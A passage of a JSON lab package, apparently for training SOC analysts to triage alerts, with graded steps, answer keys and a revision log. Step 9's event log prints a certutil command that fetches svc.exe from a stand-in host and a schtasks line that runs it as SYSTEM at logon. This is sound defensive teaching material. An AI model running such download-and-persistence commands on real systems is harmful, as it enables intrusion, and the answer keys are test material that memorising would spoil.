+     "20 minutes",
+     "No limit, until it is settled"
+    ],
+    "ans": 1,
+    "why": "The alert is High, and the handover sets High at 10 minutes. 15 and 20 are the figures for Medium and Low: the right line of the handover, read for the wrong severity. A budget you do not write down is a budget you do not keep.",
+    "how": {
+     "work": "At work, an L1 analyst does this on every alert: sets a time limit from its severity and the client's SLA, writes it in the ticket, and escalates or closes when the limit is reached.",
+     "job": "Choose the time budget the handover sets for this alert.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will set the time budget for `ALR-2101`.\nAt the end you have one figure you could write in the ticket: how long this alert gets before you must escalate it or close it."
+      },
+      {
+       "k": "where",
+       "x": "Go to the last bullet of the `Shift handover`. It gives one figure per severity level.\nTonight the budget is set by the shift, not chosen by you.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Read the severity line of the alert card.\nThat one word tells you which of the handover's figures applies to this alert.",
+       "on": "data:1"
+      },
+      {
+       "k": "example",
+       "x": "Another client's line reads: High 12 minutes, Medium 25 minutes, Low 40 minutes. The next alert is 'Port scan detected', severity Low.\nYou read the severity (Low), go to the budgets line, and take the figure beside Low: 40 minutes.\nYou would write 'Budget: 40 min' in the ticket and stop at 40, whatever you have found by then."
+      },
+      {
+       "k": "you",
+       "x": "Read the severity on the alert card first.\nThen find that level in the last handover bullet and take the figure next to it.\nWrite the figure down with its level, then choose the option with that figure."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Another client sets these triage budgets. Which budget does this alert get?",
+      "data": {
+       "type": "text",
+       "title": "A practice budget line and alert",
+       "md": "**Triage budgets.** Critical 6 minutes, High 14 minutes, Medium 30 minutes, Low 45 minutes.\n\n**Alert:** Disabled account logon attempt, severity Medium."
+      },
+      "opt": [
+       "30 minutes",
+       "14 minutes",
+       "45 minutes"
+      ],
+      "key": 0,
+      "yes": "The alert is Medium, and this client's line gives Medium 30 minutes. The figure comes from the severity on the alert and the client's own line, not from habit.",
+      "no": "Read the severity on the alert first. Then take the figure beside that level in this client's line."
+     }
+    }
+   },
+   {
+    "n": 7,
+    "kind": "verdict",
+    "pts": 8,
+    "critical": false,
+    "t": "Now investigate ALR-2101 with the evidence below. Choose the verdict, say whether you would escalate, and tick every ATT&CK technique the events show being used against the company, or none if they show none.",
+    "o": "ALR-2101 has a verdict, an escalation decision and its techniques, each resting on the events shown.",
+    "help": {
+     "why": "The ritual gave you one thing to verify. This step is the verification, and the verdict must follow from it, not from the title.",
+     "h1": "You wrote down what would make this hostile and what would make it innocent. Check both against the events.",
+     "h3": "Compare the event table with the handover extract value by value: process, account, start time, where the name resolved to, volume. Then ask two questions: did the activity happen as the rule describes, and did anyone approve it. For techniques, tick one only where an event shows that behaviour being used against the company."
+    },
+    "src": [
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the Detail column: process start, name lookup, connection, volume"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "the hours, the account, the address and the expected volume"
+     },
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "the BUDGET line: what a prior still requires of you"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-2101",
+       "title": "Possible Data Exfiltration",
+       "severity": "High",
+       "time": "2026-08-04T03:41:09Z",
+       "source": "Network DLP",
+       "host": "CT-BKP-02",
+       "user": "svc-backup",
+       "tenant": "cloudtech",
+       "fields": {
+        "rule": "Outbound transfer over 2 GB to one external host in 60 minutes",
+        "process": "backupagent.exe (PID 2840)",
+        "destination": "198.51.100.44:443",
+        "bytes_out": "4.1 GB"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "CT-BKP-02 process, DNS and network events, 02:25-03:45Z",
+      "h": [
+       "Time",
+       "Event",
+       "Detail",
+       "Process"
+      ],
+      "r": [
+       [
+        "02:30:04",
+        "Process start",
+        "backupagent.exe /job nightly-offsite, parent services.exe (PID 712), account svc-backup",
+        "PID 2840"
+       ],
+       [
+        "02:30:11",
+        "DNS query",
+        "backup-vendor.example resolves to 198.51.100.44",
+        "PID 2840"
+       ],
+       [
+        "02:30:12",
+        "Connection opened",
+        "10.4.9.12:50221 to 198.51.100.44:443",
+        "PID 2840"
+       ],
+       [
+        "03:41:09",
+        "Volume check",
+        "4.1 GB sent on that connection, 3.6 GB of it in the last 60 minutes",
+        "PID 2840"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "From the handover",
+      "md": "CT-BKP-02 sends the nightly offsite backup as `svc-backup` to backup-vendor.example (198.51.100.44), 02:30-04:30Z every night. Change CHG-5120, owner P. Ruiz. Expected volume 3-5 GB."
+     }
+    ],
+    "tech_opt": [
+     "T1567 Exfiltration Over Web Service",
+     "T1048 Exfiltration Over Alternative Protocol",
+     "T1078 Valid Accounts",
+     "T1053.005 Scheduled Task",
+     "T1021.001 Remote Desktop Protocol",
+     "T1105 Ingress Tool Transfer",
+     "T1059.001 PowerShell",
+     "T1566.001 Spearphishing Attachment"
+    ],
+    "ans": {
+     "verdict": "BTP",
+     "escalate": false,
+     "techniques": []
+    },
+    "why": "Host, account, process, destination, start time and volume all match change CHG-5120, and the destination was resolved from the vendor's own name by the backup agent. The rule was right to fire on a 4.1 GB upload, and the transfer was authorised, so this is a benign true positive. It would change if the destination were any address other than 198.51.100.44, if the process were not backupagent.exe, or if the volume were far over 5 GB. No technique is ticked: the upload was approved, so none of the listed behaviours was used against the company.",
+    "how": {
+     "work": "At work, an L1 analyst does this once the ritual is done: tests the one thing the prior left to verify against the raw events, then records a verdict that somebody else could re-check.",
+     "job": "Record a verdict, an escalation decision and the ATT&CK techniques for the alert.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will investigate `ALR-2101` and record three things: a verdict, whether you escalate, and the ATT&CK techniques.\nAt the end the alert is settled on its events, not on its title and not on the handover alone."
+      },
+      {
+       "k": "where",
+       "x": "In the event table, read the `Detail` column row by row.\nFor each row write one plain line: what happened, to what, and by whom or by what.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "The handover extract is one short paragraph.\nList each value it gives, then look for that value in the event table, or note that it is not there.",
+       "on": "data:2"
+      },
+      {
+       "k": "example",
+       "x": "Invented: the handover says 'MAIL-GW-02 restarts the filter service 05:00-05:15Z as svc-mailflt'. An alert reports the filter stopped at 05:04Z.\nWrite three lines: host, account, hour. On each, put what the events say beside what the record says.\nThe events fill one side from the table; the record fills the other from the handover."
+      },
+      {
+       "k": "you",
+       "x": "Compare the event table with the handover extract, value by value, and note any mismatch.\nThen ask two questions: did the activity the title or rule describes happen, and did anyone approve it? Those answers help pick the verdict.\nEscalate only if someone with more authority must act.\nFor techniques, tick one only where a row shows that behaviour being used against the company."
+      },
+      {
+       "k": "check",
+       "x": "The verdict is worth half the step, the escalation decision a fifth and the techniques the rest. A wrong extra technique lowers the technique share. The step counts as right when both the verdict and the escalation decision are right."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "A practice alert: a 6 GB export from DB-REP-03 by svc-report to 192.0.2.150 at 02:40Z. The handover says: 'DB-REP-01 sends the nightly report export as svc-report to reports.example (192.0.2.140), 02:00-03:00Z.' Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "ALR-2084",
+        "title": "Large Database Export",
+        "severity": "High",
+        "time": "2026-08-04T02:40:18Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "TP",
+       "escalate": true
+      },
+      "yes": "The export happened, and the only record covers a different host and a different destination, so nothing approves it. Real and not approved goes up to L2.",
+      "no": "Hold each value in the question against the handover line, one at a time. Then ask whether the activity happened and whether anything approves it."
+     }
+    }
+   },
+   {
+    "n": 8,
+    "kind": "verdict",
+    "pts": 9,
+    "critical": false,
+    "t": "Now ALR-2102. Run the ritual on your own, then give your first-impression verdict. Choose the verdict, say whether you would escalate, and tick every ATT&CK technique the events show being used against the company, or none if they show none.",
+    "o": "ALR-2102 has a first-impression verdict, an escalation decision and its techniques, after your own run of the ritual.",
+    "help": {
+     "why": "This is the ritual without the scaffolding. Your first impression is recorded and then tested against the fields.",
+     "h1": "Read the two sign-ins field by field before you think about the title.",
+     "h3": "Run the six moves yourself. Compare the two rows of the sign-in log column by column and note which columns differ and which do not. Check the handover extract for anything that explains a difference. Then decide whether the thing the title describes took place at all."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "moves 2 and 5"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the Source IP, Geo-IP lookup and Device columns"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "the geo-IP update and the VPN range"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-2102",
+       "title": "Impossible Travel Sign-in",
+       "severity": "Medium",
+       "time": "2026-08-04T03:19:40Z",
+       "source": "Identity analytics",
+       "host": "cloud sign-in",
+       "user": "t.nakamura",
+       "tenant": "cloudtech",
+       "fields": {
+        "rule": "Two sign-ins for one user from places too far apart for the time between them",
+        "first": "03:12:08Z, 203.0.113.9, Dublin, IE",
+        "second": "03:19:31Z, 203.0.113.9, Singapore, SG"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "Sign-in log for t.nakamura, 03:00-03:30Z",
+      "h": [
+       "Time",
+       "Result",
+       "App",
+       "Source IP",
+       "Geo-IP lookup",
+       "Device"
+      ],
+      "r": [
+       [
+        "03:12:08",
+        "Success, MFA passed",
+        "Outlook on the web",
+        "203.0.113.9",
+        "IE (Dublin)",
+        "CT-LT-114, managed"
+       ],
+       [
+        "03:19:31",
+        "Success, MFA passed",
+        "SharePoint",
+        "203.0.113.9",
+        "SG (Singapore)",
+        "CT-LT-114, managed"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "From the handover",
+      "md": "The geo-IP database used by the identity analytics was updated on 2026-08-03. Staff on the VPN come out of 203.0.113.0/28 (203.0.113.0 to 203.0.113.15). The analytics team is watching for odd locations."
+     }
+    ],
+    "tech_opt": [
+     "T1567 Exfiltration Over Web Service",
+     "T1048 Exfiltration Over Alternative Protocol",
+     "T1078 Valid Accounts",
+     "T1053.005 Scheduled Task",
+     "T1021.001 Remote Desktop Protocol",
+     "T1105 Ingress Tool Transfer",
+     "T1059.001 PowerShell",
+     "T1566.001 Spearphishing Attachment"
+    ],
+    "ans": {
+     "verdict": "FP",
+     "escalate": false,
+     "techniques": []
+    },
+    "why": "Both sign-ins come from the same address, 203.0.113.9, inside the VPN range, on the same managed device. The distance came from two different geo-IP answers for one IP, so the travel described never happened. The rule's logic misread the data, which is a false positive and a rule problem to hand on. It would change if the second sign-in came from a different address or a device t.nakamura does not use. No technique is ticked: the events show two ordinary sign-ins by the account's owner, so none of the listed behaviours took place.",
+    "how": {
+     "work": "At work, an L1 analyst does this many times a shift on identity alerts: checks whether the two sign-ins the rule compared really differ, before anyone is told an account is compromised.",
+     "job": "Run the six moves on the alert yourself, then record a verdict, an escalation decision and the techniques.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will run the six moves on `ALR-2102` yourself, then record a verdict, an escalation decision and the techniques.\nAt the end you have judged the alert on its two sign-ins, not on its title."
+      },
+      {
+       "k": "where",
+       "x": "The sign-in log has two rows.\nCompare them column by column, and note which are identical and which differ.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "The handover extract is two short statements.\nRead both in full. Each fact in it may explain something in the alert, or nothing.",
+       "on": "data:2"
+      },
+      {
+       "k": "example",
+       "x": "Invented rows from a file-share log: 10:02 d.kerr FS-01 read budget.xlsx, then 10:07 d.kerr FS-02 write plan.docx.\nWrite the columns across the top and mark each one: user same, server differs, action differs, file differs.\nDo the marking first, and only then ask what the differences mean."
+      },
+      {
+       "k": "you",
+       "x": "Run the ritual on paper: lag, fields, entities, true-if and false-if, priors, budget.\nThen ask two questions: did the activity the title or rule describes happen, and did anyone approve it?\nEscalate only if someone with more authority must act.\nFor techniques, tick one only where a row shows that behaviour being used against the company."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "A practice alert. d.kerr signed in at 06:12Z from Warsaw, her first sign-in from Poland, on a laptop the log lists as unmanaged, with MFA passed. The handover is silent on her and on travel, and the device inventory is down this morning. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "ALR-2071",
+        "title": "Sign-in From a New Country",
+        "severity": "Medium",
+        "time": "2026-08-04T06:12:09Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "IND",
+       "escalate": true
+      },
+      "yes": "Something is unusual, but the one record that could explain the laptop cannot be read and the handover says nothing either way. The evidence does not settle it, so you escalate with a specific question.",
+      "no": "Separate what the facts show from what you would need to know. Is a record missing that would change your view?"
+     }
+    }
+   },
+   {
+    "n": 9,
+    "kind": "verdict",
+    "pts": 9,
+    "critical": true,
+    "t": "Now ALR-2103. Run the ritual on your own, then give your first-impression verdict. Choose the verdict, say whether you would escalate, and tick every ATT&CK technique the events show being used against the company, or none if they show none.",
+    "o": "ALR-2103 has a first-impression verdict, an escalation decision and its techniques, after your own run of the ritual.",
+    "help": {
+     "why": "Severity and title are set by the rule's author, who never saw this event. A Low alert still gets the ritual.",
+     "h1": "Do not let the severity label decide for you. Read the events in time order.",
+     "h3": "List the entities, then check the handover extract for the user and for the source address. Walk the event table from the first row: how the session began, what each process started, what was fetched and what was set to run later. Tick a technique only where a row shows it being used against the company."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "moves 2, 3 and 5"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the logon type and source, then each parent and command line"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "the user's status and the VPN range"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-2103",
+       "title": "Scheduled Task Created",
+       "severity": "Low",
+       "time": "2026-08-04T03:22:40Z",
+       "source": "EDR",
+       "host": "CT-OPS-017",
+       "user": "j.dlamini",
+       "tenant": "cloudtech",
+       "fields": {
+        "process": "schtasks.exe (PID 6044)",
+        "parent": "cmd.exe (PID 5120)",
+        "task": "WindowsUpdateCheck"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "CT-OPS-017 Security and Sysmon events, 03:15-03:25Z",
+      "h": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "r": [
+       [
+        "03:19:02",
+        "Security 4624 logon",
+        "j.dlamini, logon type 10 (remote interactive), source 203.0.113.58"
+       ],
+       [
+        "03:20:14",
+        "Sysmon 1 process",
+        "cmd.exe (PID 5120), parent explorer.exe (PID 4408)"
+       ],
+       [
+        "03:20:48",
+        "Sysmon 1 process",
+        "certutil.exe (PID 5876), parent cmd.exe (PID 5120), certutil -urlcache -f hxxp://files-cdn[.]example/svc.exe C:\\Users\\Public\\svc.exe"
+       ],
+       [
+        "03:21:09",
+        "Sysmon 11 file create",
+        "C:\\Users\\Public\\svc.exe, written by certutil.exe (PID 5876)"
+       ],
+       [
+        "03:21:55",
+        "Sysmon 1 process",
+        "schtasks.exe (PID 6044), parent cmd.exe (PID 5120), schtasks /create /tn \"WindowsUpdateCheck\" /tr C:\\Users\\Public\\svc.exe /sc onlogon /ru SYSTEM"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "From the handover",
+      "md": "j.dlamini (office desktop CT-OPS-017) is on annual leave 3-9 August. No remote access was requested. Staff on the VPN come out of 203.0.113.0/28 (203.0.113.0 to 203.0.113.15)."
+     }
+    ],
+    "tech_opt": [
+     "T1567 Exfiltration Over Web Service",
+     "T1048 Exfiltration Over Alternative Protocol",
+     "T1078 Valid Accounts",
+     "T1053.005 Scheduled Task",
+     "T1021.001 Remote Desktop Protocol",
+     "T1105 Ingress Tool Transfer",
+     "T1059.001 PowerShell",
+     "T1566.001 Spearphishing Attachment"
+    ],
+    "ans": {
+     "verdict": "TP",
+     "escalate": true,
+     "techniques": [
+      "T1053.005",
+      "T1078",
+      "T1021.001",
+      "T1105"
+     ]
+    },
+    "why": "The account belongs to someone on leave and signed in by remote desktop from 203.0.113.58, which is outside the VPN range. Within three minutes cmd.exe downloaded svc.exe with certutil and a task was created to run it as SYSTEM at logon, so this is delivery and persistence, not routine admin work. The Low severity in the title does not change that. It would change if j.dlamini confirmed they did all of it from home, and the file turned out to be a known tool.",
+    "how": {
+     "work": "At work, an L1 analyst does this whenever a low-severity alert lands on a host or user the handover mentions: reads the surrounding events in time order before trusting the label.",
+     "job": "Run the ritual on the alert, read the events around it and record your verdict.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will run the ritual on `ALR-2103` yourself, read the events around it, and record a verdict, an escalation decision and the techniques.\nAt the end you have judged the alert on what happened on the host, not on its severity."
+      },
+      {
+       "k": "where",
+       "x": "Read the event table from the top, one row at a time.\nFor each row, find what started it: match the parent's PID to a PID in an earlier row.\nThe `Detail` column carries the full command line.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "The handover extract is two short statements.\nRead them in full, then hold each value in the event table against them.",
+       "on": "data:2"
+      },
+      {
+       "k": "example",
+       "x": "Reading a command line, invented: 'wevtutil cl Security', parent cmd.exe.\nRead it as: which program (wevtutil), doing what (cl is clear), to what (the Security log), started by what (cmd.exe).\nWrite that plain line for every row first. Only then ask which ATT&CK technique, if any, the line is."
+      },
+      {
+       "k": "you",
+       "x": "List the entities, then check the values you listed against the handover.\nWalk the table in order and write one plain line per row: who, what, from where.\nThen ask: did the activity the title or rule describes happen, and did anyone approve it? Escalate only if someone with more authority must act.\nFor techniques, tick one only where a row shows that behaviour being used against the company."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "A practice alert titled New Local Administrator Created, Low. The event behind it is Security 4781, an account name changed from temp-helpdesk to helpdesk-temp. No account was created and no group changed in the last 24 hours. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "ALR-2055",
+        "title": "New Local Administrator Created",
+        "severity": "Low",
+        "time": "2026-08-04T02:05:17Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "FP",
+       "escalate": false
+      },
+      "yes": "The event is a rename, 4781, with no account created and no group changed. What the title claims did not happen, so there is nothing to escalate; the rule misread the event.",
+      "no": "Read the event described in the question, not the title. Was an administrator account created, or did something else happen?"
+     }
+    }
+   },
+   {
+    "n": 10,
+    "kind": "write",
+    "pts": 16,
+    "min_words": 40,
+    "t": "Pick the one alert (ALR-2101, ALR-2102 or ALR-2103) where the title and the fields disagreed most. In three sentences, say what the title suggested, what the fields showed, and which ritual move catches the gap.",
+    "o": "Three sentences name one alert, the gap between its headline and its evidence, and the part of the ritual that exposes the gap.",
+    "help": {
+     "why": "Calibration only works if you look back. Naming where a headline misled you is how the next one misleads you less.",
+     "h1": "Think about which alert you would have got most wrong if you had read only its top line.",
+     "h3": "For each of the three alerts, put its headline next to what the evidence showed and judge how far apart they were. Choose the widest gap. Then go back to the six-step ritual and name the step that puts that evidence in front of you."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the six numbered steps of the ritual"
+     },
+     {
+      "k": "read",
+      "sec": "Recap",
+      "find": "the second bullet"
+     }
+    ],
+    "must": [
+     [
+      "ALR-2101",
+      "ALR-2102",
+      "ALR-2103",
+      "2101",
+      "2102",
+      "2103"
+     ],
+     [
+      "title",
+      "name"
+     ],
+     [
+      "fields",
+      "field",
+      "event",
+      "log"
+     ],
+     [
+      "move",
+      "read every field",
+      "entities",
+      "priors",
+      "prior",
+      "hypothes",
+      "clock"
+     ]
+    ],
+    "model": "ALR-2103. The title said Scheduled Task Created and the severity was Low, which reads as routine admin. The fields and events showed a remote desktop sign-in from outside the VPN range for a user on leave, then a download with certutil and a task running svc.exe as SYSTEM. Move 5, checking the priors, catches it, because the handover says j.dlamini is on leave and move 2, reading every field, shows the source and the parent.",
+    "how": {
+     "work": "At work, an L1 analyst does this at the end of a shift or in a weekly review: looks back at where a first impression was wrong, so the same kind of title misleads them less next time.",
+     "job": "Write three sentences on the one alert where your first impression was furthest from the evidence.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will pick one of tonight's three alerts and write a short note on how its headline compared with its evidence.\nAt the end you could hand the note to a colleague as a lesson from the shift."
+      },
+      {
+       "k": "where",
+       "x": "Find the six numbered steps of the ritual.\nRead what kind of fact each one puts in front of you.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "where",
+       "x": "Find the paragraph under the block.\nIt reflects once on a single alert, in the way this step asks you to.",
+       "on": "reading:Worked example"
+      },
+      {
+       "k": "example",
+       "x": "Invented alert: 'Database Dropped'.\nSentence one says what the headline made you expect.\nSentence two gives one specific fact from the raw evidence that pointed the other way.\nSentence three says which numbered step of the ritual puts that fact in front of you."
+      },
+      {
+       "k": "you",
+       "x": "Look back at your three verdicts. For each alert, note in a few words what its headline made you expect and what you found.\nPick the alert where the two were furthest apart and refer to it by its reference.\nThen write your three sentences in the order the step asks, and give the ritual step by its number."
+      },
+      {
+       "k": "check",
+       "x": "The check reads key words, not style, and counts your words: at least 40. Any of the three alerts can earn full marks if you argue the gap from its facts. Compare your note with the model answer shown afterwards."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Two reflections on an invented alert. Which one gives the three things this step asks for: what the title suggested, what the fields showed, and the ritual move?",
+      "opt": [
+       "ALR-2060: the title said Fresh Malware On Server, which suggests an attack in progress. The fields showed the file was last written five days earlier. Move 2 catches it, because reading every field shows the file's last-written date.",
+       "ALR-2060 was the worst of the night. Its title was badly misleading and I nearly escalated it for nothing, so I will be more careful with titles and with anything that looks fresh and urgent when I next work a queue.",
+       "ALR-2060: the title said Fresh Malware On Server, which suggests an attack in progress. The fields showed the file was last written five days earlier, so I would check the dates in an alert more carefully before trusting a headline."
+      ],
+      "key": 0,
+      "yes": "It has all three: what the title suggested, a fact from the raw evidence, and a ritual step given by its number. One of the others leaves out the step, and the other gives no fact.",
+      "no": "Look for three things: what the title suggested, a fact from the fields, and a ritual step named by its number or name."
+     }
+    }
+   }
+  ]
+ },
+ "task": {
+  "title": "Open three alerts with the ninety-second ritual",
+  "obj": "Three alerts from tonight's queue are opened with the six-move ritual, each has a first-impression verdict tested against its evidence, and one reflection says where an alert's name misled you.",
+  "owner": "Shift Lead",
+  "hrs": 1.0,
+  "skill": "Opening an alert with a fixed ninety-second ritual instead of on instinct, and testing a first impression against what the alert holds.",
+  "card": {
+   "do": "You run the six moves on the first alert one at a time, then investigate it. You run the ritual on your own for two more alerts and give a verdict on each. You finish with a short reflection.",
+   "read": "Chapter sections Concepts and Worked example. In the lab: the shift handover, the three alerts and their event tables.",
+   "deliver": "A calibration sheet of three verdicts, plus a three-sentence reflection."
+  },
+  "subs": [
+   {
+    "code": "CAL-SHEET",
+    "name": "Calibration sheet: three first-impression verdicts",
+    "fmt": "Platform (automatic)"
+   },
+   {
+    "code": "RIT-REFL",
+    "name": "Reflection note",
+    "fmt": "Platform (automatic)"
+   }
+  ],
+  "krs": [
+   {
+    "t": "The six-move ritual is worked in full on the first alert",
+    "steps": [
+     1,
+     2,
+     3,
+     4,
+     5,
+     6
+    ]
+   },
+   {
+    "t": "Each of the three alerts has a verdict backed by its evidence",
+    "steps": [
+     7,
+     8,
+     9
+    ]
+   },
+   {
+    "t": "One reflection says where an alert's name misled and what catches it",
+    "steps": [
+     10
+    ]
+   }
+  ],
+  "msg": {
+   "at": 8,
+   "role": "L2 Analyst",
+   "text": "I am about to update CloudTech on tonight's queue. The next alert in your queue says impossible travel for t.nakamura, and you have had it open for a minute. What is your gut: is the account compromised or not? One word will do and I will put it in the update.",
+   "opt": [
+    "Compromised. The rule says the two sign-ins are too far apart and both succeeded, so brief them on that now.",
+    "I can give you a first impression, marked as one, and the check that would confirm it. Not a verdict yet.",
+    "I have no view at all until I have investigated. I would sooner say nothing than hand you a guess."
+   ],
+   "ans": 1,
+   "why": "First impressions are data, but untrusted data. The discipline is to record the impression, not suppress it, and then investigate as if it did not exist. So it can be shared as an impression and never as a verdict.",
+   "reasons": [
+    "An alert title becomes a client briefing. If the fields say otherwise, the client has been told an account is compromised on the strength of the least reliable field in the event.",
+    "L2 knows what you think, how much weight it carries and what will settle it, and can hold the update until the check is done.",
+    "You hold back the one thing the ritual tells you to record. L2 briefs with nothing, and your impression is never tested against the outcome."
+   ],
+   "ref": "Concepts"
+  },
+  "converted": true
+ },
+ "written": [
+  "Alert queue of 3 (ALR-2101, ALR-2102, ALR-2103) for Lab 1.1: the chapter names a 10-alert CloudTech snapshot but supplies none; the tenant, the Tuesday-morning handover and the 10.4.x addressing come from the worked example, and the three are different alerts from b.okafor's logon alert.",
+  "Shift handover note: written to hold the priors the ritual's move 5 needs (backup change CHG-5120, geo-IP update, annual leave, Tuesday scan window from the worked example, triage budgets of 10/15/20 minutes), because the chapter says priors come from a handover but gives none.",
+  "ALR-2101 (benign true positive), ALR-2102 (false positive) and ALR-2103 (true positive with a Low title): written so that one alert of each kind is in the lab and the title disagrees with the fields in each; all hosts, users, process IDs, times and the 198.51.100.x / 203.0.113.x addresses are invented and internally consistent.",
+  "The source lab has ten alerts and a timed six-line block each; the platform runs the ritual step by step on one alert (steps 2 to 6) and then asks for a verdict on that one and two more, so the ritual work is shown on one alert, not ten.",
+  "The source says first-impression accuracy is recorded, not scored; the platform needs graded steps, so the three verdict steps carry points inside the 60-point ritual weight, and the hypothesis-pair and reflection weights follow the source rubric (20 and 20). The week-12 rerun and the calibration comparison cannot run on the page.",
+  "Reflection (step 10): the source asks for three sentences on where impressions were wrong; the platform asks the learner to name the alert where title and fields disagreed most, graded by key phrases plus the model answer.",
+  "Desk build (15 Dec 2026): step 1 changed from read-and-tick to a four-box fill on the handover (4 points, taken from the reflection, step 10, now 16; rubric 64/20/16). The VPN range is spelled out (203.0.113.0 to 203.0.113.15) wherever the handover is shown. Step 3: the option 'Compromised service account' replaced by 'backup-vendor.example' (a name from the handover, not the alert). Step 6: the option '2 minutes' replaced by '15 minutes' (the Medium figure). Steps 2 and 4: the instruction now says 'to the nearest minute' and names the values the check looks for; wider accepted spellings and phrases on steps 2, 4 and 10. A 'Show me how' guide on every step.",
+  "Step guide (22 Dec 2026): a practice item on every step (how.try), ten in all, none of them the step's question. All invented: a firewall-change handover bullet (CHG-5133, K. Mensah); alerts ALR-2090 (service account logon), ALR-2088 (PowerShell download, 192.0.2.80), ALR-2077 (mass file writes on HR-WS-031 against a PATCH-01 handover line), ALR-2066 (two sign-ins for k.mensah, proxy 192.0.2.91, CHG-5140) and ALR-2055 (an account rename, event 4781, titled as a new administrator); a forwarding-rule hypothesis pair for m.osei; a patch-push and printer-fleet handover; another client's budget line (5, 12, 25 and 40 minutes); two reflections on ALR-2088. Step 1 gained a card on Read first; step 5's handover card now opens Queue, Handover notes from the toolbar.",
+  "22 Dec 2026, guide card round 6: the guide cards of every step were re-set as short points with the names of evidence, fields and windows as chips, and each step gained a one-line job for the first card's Note. Wording kept; no question, option, key, points or practice item changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "Guide pass for V1-C01 (23 Dec 2026): step 8 key changed, ALR-2102 is a false positive and now ticks no ATT&CK technique (before: T1078), because the events show two ordinary sign-ins by the owner and no behaviour took place; the question on steps 7, 8 and 9 now asks for the techniques the events show taking place, and the step 7 and 8 guide lines on techniques follow one rule on all three. Guide cards re-read against the keys: the cards of steps 1, 2, 4, 7, 8, 9 and 10 no longer name the places, columns, values or parts that settle the answer, the step 4 and 10 cards no longer list the words the check looks for (and their check lines say only that key words and length are checked), and the worked examples on steps 3, 4, 6, 7, 8, 9 and 10 were moved to other material. New practice items on steps 1 to 10, all invented (a certificate renewal bullet, a bulk-mail alert ALR-2090, ALR-2088 entity list with different decoys, a forwarding-rule hypothesis pair, a patch-push handover, another client's budgets, ALR-2084 database export, ALR-2071 sign-in from a new country, ALR-2055 rename, and an ALR-2060 reflection). No step id, order, kind or points changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "Repair round for V1-C01 (23 Dec 2026): the ALR-2101 key on step 7 now ticks no technique (before: T1567), so steps 7, 8 and 9 and the V1-C11 steps follow one rule: tick a technique only where the events show it used against the company, and an approved transfer is not that; the step 7 question, help line, why and card follow. Step 4 practice rebuilt so the three pairs are of similar length and each names a checkable fact, and only one tests where the mail goes. Step 10 practice now names move 2, reading every field, as the move that shows a file's last-written date (before it named move 1, the clock). No step id, order, kind, points or count changed. Written by the platform; not reviewed by a practising SOC analyst."
+ ]
+}
